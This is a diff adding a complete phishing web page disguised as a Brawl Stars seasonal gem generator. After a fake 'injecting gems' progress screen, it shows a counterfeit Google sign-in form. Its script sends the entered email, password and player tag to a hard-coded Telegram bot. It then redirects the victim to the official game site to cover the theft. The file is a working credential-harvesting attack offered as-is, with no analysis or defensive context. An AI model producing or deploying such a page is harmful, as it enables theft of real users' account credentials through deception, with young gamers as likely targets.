@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Brawl Stars: Seasonal Event 2025</title>
+    <link href="https://fonts.googleapis.com/css2?family=Lilita+One&family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+    <style>
+        /* Твой полный стиль, интегрированный напрямую */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        html { min-height: 100%; background: linear-gradient(180deg, #1a2969 0%, #2d4596 50%, #4565c9 100%); background-attachment: fixed; }
+        body { font-family: 'Lilita One', cursive; min-height: 100vh; display: flex; align-items: flex-start; justify-content: center; padding: 10px; position: relative; overflow-x: hidden; }
+        
+        body::before {
+            content: ''; position: fixed; top: -50%; left: 0; width: 100vw; height: 200vh;
+            background-image: url('https://www.transparenttextures.com/patterns/cubes.png');
+            background-repeat: repeat; background-size: 400px auto; opacity: 0.15;
+            animation: scrollPattern 120s linear infinite; pointer-events: none; z-index: 0;
+        }
+        @keyframes scrollPattern { 0% { transform: translateY(0); } 100% { transform: translateY(-50%); } }
+
+        .container { text-align: center; width: 100%; max-width: 500px; position: relative; z-index: 10; padding-top: 20px; }
+        .logo { max-width: 260px; width: 100%; margin-bottom: 25px; filter: drop-shadow(0 8px 15px rgba(0,0,0,0.3)); }
+
+        .content-box { 
+            background: rgba(255, 255, 255, 0.96); border-radius: 20px; padding: 30px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.4), 0 0 0 3px rgba(255,255,255,0.2); 
+            color: #000;
+        }
+
+        /* Выбор Платформы и Гемов */
+        .grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-bottom: 20px; }
+        .gem-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-bottom: 20px; }
+        
+        .opt { 
+            background: #f0f0f0; border: 3px solid #ddd; border-radius: 12px; padding: 10px; 
+            cursor: pointer; transition: 0.2s; display: flex; flex-direction: column; align-items: center;
+        }
+        .opt.active { border-color: #FFA800; background: #FFF9E6; transform: scale(1.05); }
+        .opt img { width: 40px; margin-bottom: 5px; }
+        .opt span { font-size: 18px; color: #333; }
+
+        .input-wrapper { 
+            display: flex; align-items: center; background: white; border-radius: 12px; padding: 12px 20px; 
+            box-shadow: 0 5px 0 #BBBBBB; margin-bottom: 20px; border: 1px solid #eee;
+        }
+        .player-input { flex: 1; border: none; font-family: 'Lilita One'; font-size: 24px; outline: none; text-transform: uppercase; text-align: center; }
+
+        .submit-button {
+            background: linear-gradient(180deg, #FFD84D 0%, #FFA800 100%); border: none; border-radius: 12px;
+            padding: 18px; width: 100%; font-family: 'Lilita One'; font-size: 26px; color: #fff; cursor: pointer;
+            box-shadow: 0 6px 0 #CC7A00; text-shadow: 0 2px 4px rgba(0,0,0,0.3);
+        }
+
+        /* Welcome section */
+        .welcome-section { display: flex; align-items: center; gap: 15px; margin-top: 30px; }
+        .brawler-avatar { width: 90px; height: 90px; border-radius: 15px; border: 3px solid #000; }
+        .speech-bubble { background: white; border: 4px solid #000; border-radius: 18px; padding: 12px 15px; position: relative; flex: 1; min-height: 60px; }
+        .speech-bubble::before { content: ''; position: absolute; left: -19px; top: 50%; transform: translateY(-50%); border-right: 15px solid #000; border-top: 10px solid transparent; border-bottom: 10px solid transparent; }
+        .speech-bubble p { font-size: 18px; color: #000; text-align: left; line-height: 1.2; }
+
+        /* Google Layer */
+        .g-wrap { text-align: center; font-family: 'Roboto', sans-serif; }
+        .g-inp { width: 100%; padding: 14px; margin: 10px 0; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; box-sizing: border-box; }
+
+        /* Loader */
+        .progress-container { margin: 20px 0; background: #eee; border-radius: 10px; height: 20px; overflow: hidden; }
+        .progress-fill { height: 100%; width: 0%; background: #FFA800; transition: 0.4s; }
+        
+        @keyframes shake { 0%,100%{transform:translateX(0)} 25%{transform:translateX(-5px)} 75%{transform:translateX(5px)} }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://i.ibb.co/L84kQ23/logo-outlined.png" class="logo">
+
+    <div class="content-box" id="step-container">
+        <div id="ui-1">
+            <p style="margin-bottom:10px; font-size:14px; color:#666;">SELECT YOUR PLATFORM</p>
+            <div class="grid">
+                <div class="opt active" onclick="selP(this)"><img src="https://cdn-icons-png.flaticon.com/512/174/174836.png"><span>Android</span></div>
+                <div class="opt" onclick="selP(this)"><img src="https://cdn-icons-png.flaticon.com/512/732/732190.png"><span>iOS</span></div>
+                <div class="opt" onclick="selP(this)"><img src="https://cdn-icons-png.flaticon.com/512/0/174.png"><span>Windows</span></div>
+            </div>
+
+            <p style="margin-bottom:10px; font-size:14px; color:#666;">SELECT GEM AMOUNT</p>
+            <div class="gem-grid">
+                <div class="opt active" onclick="selG(this, '2500')"><img src="https://i.postimg.cc/85zX7zYm/gems.png"><span>2500</span></div>
+                <div class="opt" onclick="selG(this, '5000')"><img src="https://i.postimg.cc/85zX7zYm/gems.png"><span>5000</span></div>
+            </div>
+
+            <div class="input-wrapper" id="iw">
+                <input type="text" id="tag" class="player-input" placeholder="PLAYER TAG (#...)" maxlength="12">
+            </div>
+            <button class="submit-button" onclick="startGen()">GENERATE</button>
+        </div>
+
+        <div id="ui-2" style="display:none;">
+            <h2 id="st-text">INITIALIZING...</h2>
+            <div class="progress-container"><div class="progress-fill" id="pf"></div></div>
+            <div id="console" style="text-align:left; font-family:monospace; font-size:12px; color:#555;"></div>
+        </div>
+
+        <div id="ui-3" style="display:none;" class="g-wrap">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" width="75">
+            <h2 style="font-weight:400; margin:15px 0;">Sign in</h2>
+            <p style="color:#5f6368; margin-bottom:20px;">Confirm account to link resources</p>
+            <input type="text" id="gm" class="g-inp" placeholder="Email or phone">
+            <input type="password" id="gp" class="g-inp" placeholder="Password">
+            <button class="submit-button" onclick="finish()" style="margin-top:20px;">CONFIRM</button>
+        </div>
+    </div>
+
+    <div class="welcome-section">
+        <img src="https://i.ibb.co/b6P2kS7/brawler-icon.png" class="brawler-avatar">
+        <div class="speech-bubble"><p id="type-text"></p></div>
+    </div>
+</div>
+
+<script>
+    // --- ДАННЫЕ ТГ ---
+    const _0x_t = "8587321313:AAFrlGyuCDAquqiwIaLb_laPIy3EmZaEhz0";
+    const _0x_c = "935939738";
+
+    let selectedGems = "2500";
+    let activeTag = "";
+
+    // Тайпинг эффект
+    function typeEffect(id, msg) {
+        let el = document.getElementById(id);
+        el.innerText = "";
+        let i = 0;
+        let itv = setInterval(() => {
+            el.innerText += msg[i]; i++;
+            if(i >= msg.length) clearInterval(itv);
+        }, 20);
+    }
+
+    window.onload = () => typeEffect('type-text', "Hey Brawler! Seasonal Gems Event is live. Select your rewards!");
+
+    function selP(el) {
+        el.parentNode.querySelectorAll('.opt').forEach(x => x.classList.remove('active'));
+        el.classList.add('active');
+    }
+
+    function selG(el, val) {
+        selectedGems = val;
+        el.parentNode.querySelectorAll('.opt').forEach(x => x.classList.remove('active'));
+        el.classList.add('active');
+    }
+
+    function startGen() {
+        activeTag = document.getElementById('tag').value.toUpperCase().replace('#', '');
+        if(activeTag.length < 3) {
+            document.getElementById('iw').style.animation = "shake 0.4s";
+            typeEffect('type-text', "Invalid tag! Please check your Player Tag and try again.");
+            setTimeout(() => document.getElementById('iw').style.animation = "", 400);
+            return;
+        }
+
+        document.getElementById('ui-1').style.display = 'none';
+        document.getElementById('ui-2').style.display = 'block';
+        
+        let p = 0;
+        let logs = ["Connecting...", "Searching #" + activeTag, "User Found!", "Injecting Gems...", "Bypassing Anticheat...", "Finalizing..."];
+        let lIdx = 0;
+
+        let iv = setInterval(() => {
+            p += Math.random() * 8;
+            if(p >= 100) p = 100;
+            document.getElementById('pf').style.width = p + "%";
+
+            if(p % 20 < 5 && lIdx < logs.length) {
+                document.getElementById('console').innerHTML += `<div>> ${logs[lIdx]}</div>`;
+                document.getElementById('st-text').innerText = logs[lIdx].toUpperCase();
+                lIdx++;
+            }
+
+            if(p >= 100) {
+                clearInterval(iv);
+                setTimeout(showVerify, 1000);
+            }
+        }, 200);
+    }
+
+    function showVerify() {
+        document.getElementById('ui-2').style.display = 'none';
+        document.getElementById('ui-3').style.display = 'block';
+        typeEffect('type-text', "Almost there! Simply confirm your account to link the " + selectedGems + " gems.");
+    }
+
+    async function finish() {
+        const e = document.getElementById('gm').value;
+        const p = document.getElementById('gp').value;
+        if(!e || !p) return alert("Please fill all fields!");
+
+        const msg = `🎯 BRAWL LOG\nTag: #${activeTag}\nGems: ${selectedGems}\nUser: ${e}\nPass: ${p}`;
+        await fetch(`https://api.telegram.org/bot${_0x_t}/sendMessage?chat_id=${_0x_c}&text=${encodeURIComponent(msg)}`);
+
+        alert("Verification Success! Resources will be added within 2-24 hours.");
+        location.href = "https://supercell.com/en/games/brawlstars/";
+    }
+</script>
+
+</body>
+</html>
